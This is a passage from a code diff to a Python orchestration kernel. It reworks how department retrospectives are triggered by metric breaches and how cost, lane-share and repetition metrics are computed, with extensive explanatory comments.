+                        "SELECT id FROM tasks WHERE dept_id=? AND stage IS NULL ORDER BY created_at DESC LIMIT 1",
+                        (d["id"],)).fetchone()
+                    if last:
+                        with write_txn(self.wconn):
+                            self.work._event("task", last["id"], None, None,
+                                             "out of bounds with no steward to review it: "
+                                             + "; ".join(breaches)[:600], actor="kernel")
+                    self._incident(f"Department out of bounds and no steward: {d['slug']}",
+                                   "No employee in this department performs the retro stage, so a metric "
+                                   "breach had no actuator: the sensor ran, the review was skipped, and "
+                                   "nothing was opened. " + "; ".join(breaches))
+                    out.append({"dept_retro": None, "dept": d["slug"], "proposals": len(props),
+                                "breaches": breaches, "stewardless": True})
+                continue
             if len(props) < int(c["dept_retro_min_proposals"]) and not breaches:
                 continue
-            last = self.wconn.execute("SELECT max(created_at) FROM tasks WHERE stage IS NULL AND task_class='retro' "
-                                      "AND dept_id=?", (d["id"],)).fetchone()[0]
+            last_row = self.wconn.execute("SELECT id, max(created_at) FROM tasks WHERE stage IS NULL "
+                                          "AND task_class='retro' AND dept_id=?", (d["id"],)).fetchone()
+            last = last_row[1] if last_row else None
             open_ = self.wconn.execute("SELECT 1 FROM tasks WHERE stage IS NULL AND task_class='retro' AND dept_id=? "
                                        "AND status='open'", (d["id"],)).fetchone()
             due = last is None or last < (datetime.now(timezone.utc) - timedelta(days=int(c["dept_retro_days"]))
                                           ).strftime("%Y-%m-%dT%H:%M:%S.%fZ")
-            if open_ or not (due or len(props) >= 5):
+            # A breach MAKES the retro due. It used to bypass only the proposals gate, so after the
+            # first retro a 100% rejection rate produced no second one for up to `dept_retro_days`
+            # — the sensor was computed every two minutes and acted on never. The guard that covers
+            # this (`test_a_rate_past_its_bound_makes_a_department_retro_due`) never had a prior
+            # retro in its fixture, so `last is None → due=True` masked it.
+            #
+            # It must not bypass the CLOCK either. A breach that persists would then open a retro
+            # on every tick, and a retro is work with a body behind it — the loop would spend the
+            # very tokens the discipline exists to save. So the breach path has its own, much
+            # shorter cadence: a department out of bounds is reviewed within the day, not in seven,
+            # and not on every heartbeat either.
+            # A review is opened by NEW evidence: what has happened since the department's LAST
+            # review. Measured 2026-11-13: the breach was read over the whole thirty-day window,
+            # so a department that had been reviewed and had not moved was reviewed AGAIN, every
+            # day, for a month -- thirty retros, ~5.2M tokens, and every one of them saying the
+            # same thing. The review asks "what changed?"; nothing changed, so the kernel says
+            # so (an event, which costs nothing) instead of buying a body to say it again.
+            # The DISPLAY still shows the thirty-day breach -- the department IS out of bounds;
+            # what has not happened is NEW evidence, and the two are different facts.
+            new_evidence = self._metric_breaches(d["slug"], since=last) if last else breaches
+            breach_due = bool(new_evidence) and (
+                last is None or last < (datetime.now(timezone.utc) - timedelta(
+                    days=int(c["dept_retro_breach_days"]))).strftime("%Y-%m-%dT%H:%M:%S.%fZ"))
+            if breaches and not new_evidence and last_row and last_row[0]:
+                # Still out of bounds, nothing new since the review: say so on the review's own
+                # trail, which is free, and do not buy a body to say it again.
+                with write_txn(self.wconn):
+                    self.work._event("task", last_row[0], None, None,
+                                     "still out of bounds, and nothing new since this review: "
+                                     + "; ".join(breaches)[:600], actor="kernel")
+            if open_ or not (due or len(props) >= 5 or breach_due):
                 continue
             with write_txn(self.wconn):
                 w = self.work._add_work(f"Department retro: {d['slug']} {now()[:10]}",
-                                        f"Review {len(props)} pending proposals and the department's metrics "
-                                        "(`holon metrics --dept " + d["slug"] + "`); turn what should change into actions."
+                                        f"Review {len(props)} pending proposals and the department's numbers, "
+                                        "which are in your brief; turn what should change into actions."
                                         + "".join(f"\nOut of bounds: {b}." for b in breaches),
                                         dept=d["id"], source="kernel", requested_by="kernel", task_class="retro",
                                         expand=False)
@@ -3118,25 +4998,58 @@ class Kernel:
             out.append({"dept_retro": w["id"], "dept": d["slug"], "proposals": len(props), "breaches": breaches})
         return out
 
-    def _metric_breaches(self, dept: str) -> list[str]:
-        """The department's rates past their [metrics] bounds, over enough samples to mean something."""
-        c, m = self.config["metrics"], self.metrics(dept)
+    def _metric_breaches(self, dept: str, since: str | None = None) -> list[str]:
+        """The department's rates past their [metrics] bounds, over enough samples to mean something.
+
+        `since` narrows the window -- the retro loop asks for what has happened since the
+        department's LAST review, so a review is opened by NEW evidence and not by a breach that
+        has already been reviewed and not acted on.
+
+        A bound may only name a real metric. `load_config` merges any key from `holon.toml`
+        without validating it, and `holon lint` only warns on an unknown one — so a name that is
+        not a metric used to raise `KeyError` here and kill the heartbeat. A dead heartbeat means
+        no dispatch, no retros, no incidents and no backup, over one plausible config line.
+        """
+        c, m = self.config["metrics"], self.metrics(dept, since=since)
         out = []
         for key, bound in c.items():
             name, _, side = key.rpartition("_")
-            if side not in ("min", "max") or m[name]["value"] is None or m[name]["n"] < int(c["min_samples"]):
+            if side not in ("min", "max"):
                 continue
-            v = m[name]["value"]
+            metric = m.get(name)
+            if not isinstance(metric, dict) or "value" not in metric or "n" not in metric:
+                continue
+            if metric["value"] is None or metric["n"] < int(c["min_samples"]):
+                continue
+            # A rate's own maximum (1.0) is unreachable and so is off by itself — which is why
+            # `agent_share_max` defaults to 1.0. For a bound that is NOT a rate, `0` is the
+            # repo's "no cap" value (as in [budget]) — but ONLY for the key that documents it.
+            # It used to be off for every `_max`, which silently redefined the four rate bounds
+            # that came first: `rejection_rate_max = 0` is the real bound "no rejections
+            # allowed", and it read as "no bound at all".
+            if side == "max" and bound == 0 and key in METRIC_ZERO_IS_OFF:
+                continue
+            v = metric["value"]
             if v < bound if side == "min" else v > bound:
-                counter = m[name]["counter"]
-                out.append(f"{name} {v} is {'below' if side == 'min' else 'above'} {bound} over {m[name]['n']} "
-                           f"(its counter-metric {counter} is {m[counter]['value']})")
+                counter = metric.get("counter")
+                paired = f" (its counter-metric {counter} is {m[counter]['value']})" if counter in m else ""
+                # The task class is what a steward needs to draft the command that replaces the
+                # repetition, so the breach says which class it is.
+                cls = f" in {metric['task_class']}" if metric.get("task_class") else ""
+                out.append(f"{name}{cls} {v} is {'below' if side == 'min' else 'above'} {bound} over "
+                           f"{metric['n']}{paired}")
         return out
 
     # ── sensors for the loops: what stewards, heads and the Chair steer by ──
-    def metrics(self, dept: str | None = None, days: int = 30) -> dict:
-        """Each metric is paired with its counter-metric so a department cannot improve one by damaging another."""
-        since = (datetime.now(timezone.utc) - timedelta(days=days)).strftime("%Y-%m-%dT%H:%M:%S.%fZ")
+    def metrics(self, dept: str | None = None, days: int = 30, since: str | None = None) -> dict:
+        """Each metric names the counter-metric that would show the cost of improving it, and a
+        breach prints both — so the reader sees the number and the cost together. The pairing is
+        a label, not a gate: nothing here stops a department trading one metric for another.
+
+        `since` is the window's start, when the caller has one that is not "days ago" -- the
+        retro loop asks for the evidence since the department's LAST review, which is a different
+        question from "the last thirty days"."""
+        since = since or (datetime.now(timezone.utc) - timedelta(days=days)).strftime("%Y-%m-%dT%H:%M:%S.%fZ")
         dept_id = self.org.dept(dept)["id"] if dept else None
         where, args = "t.created_at>?", [since]
         if dept_id:
@@ -3154,12 +5067,57 @@ class Kernel:
                     "AND {where}")
         cost = q("SELECT sum(r.cost), sum(coalesce(r.tokens_in,0)+coalesce(r.tokens_out,0)) FROM runs r JOIN tasks t "
                  "ON t.id=r.task_id WHERE {where}")
+        # How many of those runs carry a price at all. A department where every run is unpriced has
+        # a BLIND sensor, and the metric that scores the whole token-less discipline read 0.0 on
+        # the live instance (2026-11-13: 0 of 530 runs priced) -- a number that reads as "free" and
+        # means "unmeasured". So: no sample when nothing is priced, and the count of unpriced runs
+        # beside it. `unpriced_runs` is the honest denominator's other half.
+        priced = q("SELECT count(*), sum(r.cost IS NOT NULL) FROM runs r JOIN tasks t ON t.id=r.task_id "
+                   "WHERE {where}")
         verified = q("SELECT count(*) FROM outputs o JOIN tasks t ON t.id=o.task_id WHERE o.verified=1 AND {where}")[0]
+        # The denominator of the cost metric is the results the department produced that it can
+        # stand behind: a BODY's result once a verifier verified it, and a SCRIPT's result once its
+        # checks passed (the token-less lane never wakes a verifier, so `verified` stays NULL for
+        # it -- and a script that breached closes failed, so it is not counted either).
+        # Measured 2026-11-13: counting only `verified=1` made a department whose work had moved
+        # to the script lane read `None` (0 results), and adding five script works to a department
+        # left the metric at exactly $1.00 -- the number the whole discipline exists to move was
+        # blind to the automation it exists to produce.
+        script_results = q("SELECT count(*) FROM tasks t WHERE t.stage='execute' AND t.status='done' "
+                           "AND t.outcome='success' AND t.lane='script' AND {where}")[0]
+        results = verified + script_results
         judged = q("SELECT count(*), sum(v.outcome='pass') FROM events e JOIN tasks t ON t.id=e.entity_id JOIN tasks v "
                    "ON v.parent_id=t.id AND v.stage='verify' AND v.status='done' WHERE e.entity='task' AND "
                    "e.note LIKE 'rubric pass%' AND {where}")
-        lanes = {r[0]: r[1] for r in self.wconn.execute(
-            f"SELECT t.lane, count(*) FROM tasks t WHERE t.stage IS NULL AND {where} GROUP BY t.lane", args)}
+        # ONE pass over the department's work, grouped by lane and by task class: the lane mix and
+        # the most frequent body-waking kind of job are the same rows read two ways. Two scans
+        # cost +12.8% per department per heartbeat, and `_department_retros` runs this for every
+        # department on every tick.
+        #
+        # An operation's firings are EXCLUDED from the repetition count. They share the
+        # operation's task class by construction, so an hourly operation looks like 24 repeats a
+        # day — and the answer to an operation that fires all day is to move ITS lane to script,
+        # which the lane rules already decide, not to open a retro about it every day.
+        #
+        # The KERNEL's own work is excluded for the same reason, and it is the larger leak: an
+        # incident work carries the task class of the job it is investigating, so the loop that
+        # exists to detect repetition was charged with its own repetition. Measured live
+        # (2026-11-13): `repeat_count` read 845 and the class it named was `incident` — the
+        # kernel's own machinery, and the one class a steward must never be told to automate.
+        ad_hoc = ("CASE WHEN t.source IN ('schedule','kernel') THEN NULL ELSE t.task_class END")
+        lanes, repeats = {}, {}
+        for lane, cls, c in self.wconn.execute(
+                f"SELECT t.lane, {ad_hoc}, count(*) FROM tasks t WHERE t.stage IS NULL AND {where} "
+                f"GROUP BY t.lane, {ad_hoc}", args):
+            lanes[lane] = lanes.get(lane, 0) + c
+            if cls is not None and lane in ("fast", "full"):
+                repeats[cls] = repeats.get(cls, 0) + c
+        # The most frequent body-waking kind of job, and how many times it was done. A rate would
+        # be wrong here: "results per body" reads a small team as repetitive and a big one as
+        # varied, when the question is whether the SAME KIND of job keeps coming back. The tie is
+        # broken by name, so the number does not wobble between two equally busy classes.
+        top_class = max(repeats.items(), key=lambda kv: (kv[1], kv[0])) if repeats else None
+        woken = lanes.get("fast", 0) + lanes.get("full", 0)
         cycle = {r[0]: round(r[1], 2) for r in self.wconn.execute(
             "SELECT t.stage, avg((julianday(r.ended_at)-julianday(r.started_at))*24) FROM runs r JOIN tasks t "
             f"ON t.id=r.task_id WHERE r.status='succeeded' AND {where} GROUP BY t.stage", args) if r[1] is not None}
@@ -3179,15 +5137,32 @@ class Kernel:
                                  "counter": "rework_rate"},
             "rework_rate": {"value": ratio(execs[1] or 0, execs[0]), "n": execs[0], "counter": "first_pass_rate"},
             "gate_latency_h": {"value": round(gates[1], 2) if gates[1] is not None else None,
-                               "counter": "rejection_rate"},
+                               "n": gates[0], "counter": "rejection_rate"},
             "rejection_rate": {"value": ratio(gates[2] or 0, gates[0]), "n": gates[0], "counter": "gate_latency_h"},
             "cycle_time_h_by_stage": cycle,
             "backlog": {"ready_stages": backlog[0], "oldest_age_h": backlog_age_h},
-            "research_reuse": {"value": ratio(terrain[1] or 0, terrain[0]), "counter": "first_pass_rate"},
-            "cost_per_verified_result": {"value": ratio(cost[0] or 0, verified), "tokens": cost[1] or 0,
+            "research_reuse": {"value": ratio(terrain[1] or 0, terrain[0]), "n": terrain[0],
+                               "counter": "first_pass_rate"},
+            "cost_per_verified_result": {"value": ratio(cost[0] or 0, results) if (priced[1] or 0) else None,
+                                         "tokens": cost[1] or 0,
+                                         "n": results if (priced[1] or 0) else 0,
+                                         "unpriced_runs": (priced[0] or 0) - (priced[1] or 0),
                                          "counter": "verify_pass_rate"},
             # of results the rubric judge passed that a verifier also checked, the share the verifier passed
             "rubric_agreement": {"value": ratio(judged[1] or 0, judged[0]), "n": judged[0],
                                  "counter": "verify_pass_rate"},
             "work_by_lane": lanes,
+            # The token economy, measured. `agent_share` is the share of the department's work in
+            # a body-waking lane. The kernel does NOT default to the cheapest lane — ordinary work
+            # starts in `full` (work.py: `_add_work(..., lane="full")`), because the kernel will not
+            # guess that a piece of work is deterministic; the cheapest lane has to be asked for.
+            # `repeat_count` is how many times the department did its single most frequent
+            # body-waking kind of job — that repetition is the signal that the job is a command,
+            # not a judgement. Both name `first_pass_rate` as the metric that would show the
+            # quality cost; the pairing is a label the breach prints, not a gate.
+            "agent_share": {"value": ratio(woken, sum(lanes.values())),
+                            "n": sum(lanes.values()), "counter": "first_pass_rate"},
+            "repeat_count": {"value": top_class[1] if top_class else 0, "n": woken,
+                             "task_class": top_class[0] if top_class else None,
+                             "counter": "first_pass_rate"},
         }
